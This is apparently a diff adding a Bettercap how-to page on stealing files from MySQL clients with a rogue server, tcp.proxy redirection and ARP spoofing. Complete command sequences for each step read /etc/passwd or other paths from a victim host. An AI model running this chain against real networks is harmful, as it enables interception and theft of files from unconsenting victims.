@@ -1,0 +1,180 @@
+---
+title: "How to Steal Files with a Rogue MySQL Server"
+description: "Chain Bettercap mysql.server, tcp.proxy and arp.spoof to impersonate a MySQL server, request a local file from a connecting client, and capture the response."
+sidebar:
+  hidden: true
+howto:
+  category: network
+  kind: procedure
+  modules: [mysql.server, tcp.proxy, arp.spoof]
+  difficulty: advanced
+  time: "20 min"
+  duration: PT20M
+  requirements:
+    - Bettercap 2.43.0 with root privileges for ARP spoofing and port redirection
+    - A victim host on the local subnet that connects to a MySQL server on port 3306
+    - A MySQL client that allows LOCAL INFILE requests
+    - A readable path on the victim such as /etc/passwd and permission to read it
+  reference: Bettercap 2.43.0
+  order: 130
+  steps:
+    - name: Step 1 — Identify the target and real MySQL server
+      text: Find the victim host address and the IP address of the MySQL server it connects to on port 3306.
+    - name: Step 2 — Start the rogue MySQL server with an infile target
+      text: Bind mysql.server to 127.0.0.1 on port 3306, set mysql.server.infile to the file to request, optionally set outfile to save the received buffer, and start the server.
+    - name: Step 3 — Redirect MySQL traffic with tcp.proxy
+      text: Set tcp.address and tcp.port to the real MySQL endpoint, point tcp.tunnel at the rogue server on 127.0.0.1:3306, and start tcp.proxy.
+    - name: Step 4 — Put the victim in path with ARP spoofing
+      text: Set arp.spoof.targets to the victim address and run arp.spoof on so the victim's MySQL connections are redirected through tcp.proxy.
+    - name: Step 5 — Trigger a MySQL connection from the victim
+      text: Have the victim connect to the real MySQL server with a client that enables local infile, allowing the rogue server to request the configured file.
+    - name: Step 6 — Read the captured file content
+      text: Inspect the Bettercap event log for the returned buffer or read the mysql.server.outfile path when configured to save the contents.
+    - name: Step 7 — Stop the servers and restore routing
+      text: Turn off arp.spoof, tcp.proxy and mysql.server so the victim returns to its original ARP mapping and direct MySQL path.
+---
+
+Bettercap's `mysql.server` module simulates an untrusted MySQL server to test how a client handles local file requests. Set `mysql.server.infile` to the file the server should request, such as `/etc/passwd`; the client returns its contents over the MySQL protocol if it honors LOCAL INFILE and can read that file. Capture succeeds only when the client allows local file loading.
+
+To reach a client connecting to a real MySQL server, the chain is `mysql.server` on `127.0.0.1:3306`, `tcp.proxy` redirecting the real server's traffic to that tunnel, and `arp.spoof` placing the victim in path, as in the docs `rogue-mysql-server.cap` caplet. MySQL 8 clients that leave local infile disabled send nothing, and client file permissions limit which paths can be read.
+
+## Step 1 — Identify the target and real MySQL server
+
+Determine the victim's IPv4 address and its MySQL server address. In the docs example the target is `192.168.1.236` and the impersonated server is `93.184.216.34`; replace both. The victim must be on the same local network for ARP spoofing.
+
+**Bettercap session**
+```text
+set arp.spoof.targets 192.168.1.236
+```
+
+Confirm the real MySQL service listens on port `3306`. The `tcp.address` value must match the destination the victim actually connects to, or redirection will not catch the session.
+
+**Checkpoint:** you have the victim address and the real MySQL server address, and the victim reaches that server on TCP port `3306`.
+
+## Step 2 — Start the rogue MySQL server with an infile target
+
+Configure `mysql.server` to bind localhost on port `3306`, choose the requested file with `mysql.server.infile`, and start it. The default infile is `/etc/passwd`; UNC paths are also supported per the docs. If you set `mysql.server.outfile`, the received INFILE buffer is saved to that path instead of logged.
+
+**Bettercap session**
+```text
+set mysql.server.address 127.0.0.1
+set mysql.server.port 3306
+set mysql.server.infile /etc/passwd
+mysql.server on
+```
+
+To save instead of log, add `set mysql.server.outfile ./mysql-infile.bin` before `mysql.server on`. Choose an infile path appropriate to the client platform; UNC paths work on Windows clients.
+
+**Checkpoint:** `mysql.server on` reports the rogue server is listening on `127.0.0.1:3306`.
+
+## Step 3 — Redirect MySQL traffic with tcp.proxy
+
+Set `tcp.address` to the real MySQL server address and `tcp.port` to `3306`. Configure `tcp.tunnel.address 127.0.0.1` and `tcp.tunnel.port 3306` so `tcp.proxy` forwards the intercepted stream to the rogue server, then start it.
+
+**Bettercap session**
+```text
+set tcp.address 93.184.216.34
+set tcp.port 3306
+set tcp.tunnel.address 127.0.0.1
+set tcp.tunnel.port 3306
+tcp.proxy on
+```
+
+Replace `93.184.216.34` with the real MySQL server IP from step 1. The proxy binds `tcp.proxy.address` and `tcp.proxy.port` (default `8443`) and handles iptables redirection once the spoofer pushes traffic. Start `tcp.proxy` before `arp.spoof` so the rule exists first.
+
+**Checkpoint:** `tcp.proxy on` succeeds with `tcp.address` and the tunnel values pointing at the real server and the local rogue server.
+
+## Step 4 — Put the victim in path with ARP spoofing
+
+Now enable ARP spoofing for the victim. The docs example sets `set arp.spoof.targets 192.168.1.236` before `arp.spoof on`. Full-duplex spoofing is optional if the gateway return path works, but helps when only the target side is poisoned.
+
+**Bettercap session**
+```text
+set arp.spoof.targets 192.168.1.236
+set arp.spoof.fullduplex true
+arp.spoof on
+```
+
+Replace `192.168.1.236` with the victim. With forwarding enabled by default, non-MySQL traffic still flows while port `3306` sessions go to `tcp.proxy` and the rogue server.
+
+**Checkpoint:** `arp.spoof on` starts and the victim's traffic to the real MySQL server passes through the Bettercap host.
+
+## Step 5 — Trigger a MySQL connection from the victim
+
+Have the victim open a MySQL client connection to the server address in `tcp.address`. The client must allow local infile; the docs mysql.server test uses `--enable-local-infile`. MySQL 8 clients keep local infile disabled unless explicitly enabled, and a client that refuses sends no file contents. A client command adapted from the docs is:
+
+**Shell**
+```bash
+mysql -u root -h 93.184.216.34 --enable-local-infile
+```
+
+Use the address from `tcp.address`. The docs direct-module test is `mysql -u root -h 192.168.1.123 -pasdsasad --enable-local-infile`, where the host is the `mysql.server` bind address; in the redirected chain the victim connects to the real server. Client file permissions still apply.
+
+**Checkpoint:** the victim's MySQL client reaches the rogue server through the redirect and the connection proceeds to a local file request.
+
+## Step 6 — Read the captured file content
+
+If `mysql.server.outfile` is empty, the INFILE buffer is printed in the session or event stream; find it with `events.show`. If `outfile` is set, read the saved file instead.
+
+**Bettercap session**
+```text
+events.show 40
+```
+
+Or inspect the saved buffer:
+
+**Shell**
+```bash
+cat ./mysql-infile.bin
+```
+
+If no buffer appears, the client declined LOCAL INFILE, the path was unreadable, or the victim did not connect to the `tcp.address` destination. Changing the requested file requires stopping and restarting `mysql.server`.
+
+**Checkpoint:** the requested file's contents appear in the event output or in the `mysql.server.outfile` file.
+
+## Step 7 — Stop the servers and restore routing
+
+Stop the spoofer, then `tcp.proxy`, then `mysql.server`. Turning off `arp.spoof` restores the victim's ARP cache unless `arp.spoof.skip_restore` is `true`. Stopping `tcp.proxy` clears redirection so the next MySQL connection goes directly to the real server.
+
+**Bettercap session**
+```text
+arp.spoof off
+tcp.proxy off
+mysql.server off
+```
+
+From the victim, confirm the real MySQL server is reachable and networking works. If it cannot connect, wait for ARP cache expiry or clear the entry on the victim.
+
+**Checkpoint:** all three modules report stopped and the victim connects normally to its real MySQL server.
+
+## Chain behavior and limits
+
+| Component | Setting | Role | Failure mode |
+| --- | --- | --- | --- |
+| `mysql.server` | `address 127.0.0.1`, `port 3306`, `infile` | Presents the fake server and requests the file | Client refuses LOCAL INFILE or cannot read the path |
+| `mysql.server` | `outfile` | Saves received buffer to a file instead of logging | Path not writable on the Bettercap host |
+| `tcp.proxy` | `tcp.address`, `tcp.port 3306`, `tcp.tunnel.*` | Redirects MySQL streams to the local fake server | `tcp.address` does not match the victim's destination |
+| `arp.spoof` | `targets` | Places the victim's traffic in path | Static ARP, network isolation or missing return path |
+
+## Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| `mysql.server` fails to bind | Port `3306` is already used by a local MySQL service | Stop the local service or change the rogue port and `tcp.tunnel.port` together |
+| Victim connects but no file arrives | Client local infile disabled or request refused | Use a client with local infile enabled; enable it explicitly on MySQL 8 |
+| File request returns empty or error | Client process cannot read the path | Choose a path readable by the client user |
+| No traffic reaches the rogue server | Wrong `tcp.address` or `arp.spoof` not in path | Match the real server IP and confirm the return path |
+| Outfile is not created | Directory not writable by the Bettercap process | Set `mysql.server.outfile` to a writable absolute path |
+| Victim cannot reconnect after stopping | ARP restore lag or `arp.spoof.skip_restore true` | Wait for cache expiry or clear the victim ARP entry |
+
+## Related guides
+
+- [How to Intercept SSH and TCP Traffic](/how-to/network/intercept-ssh-tcp/)
+- [How to Sniff Passwords and Hashes on a Network](/how-to/network/sniff-passwords-and-hashes/)
+- [All network how-tos](/how-to/network/)
+
+## Reference
+
+- [mysql.server reference](/modules/ethernet/servers/mysqlserver/)
+- [tcp.proxy reference](/modules/ethernet/proxies/tcpproxy/)
+- Bettercap 2.43.0 `rogue-mysql-server.cap` example
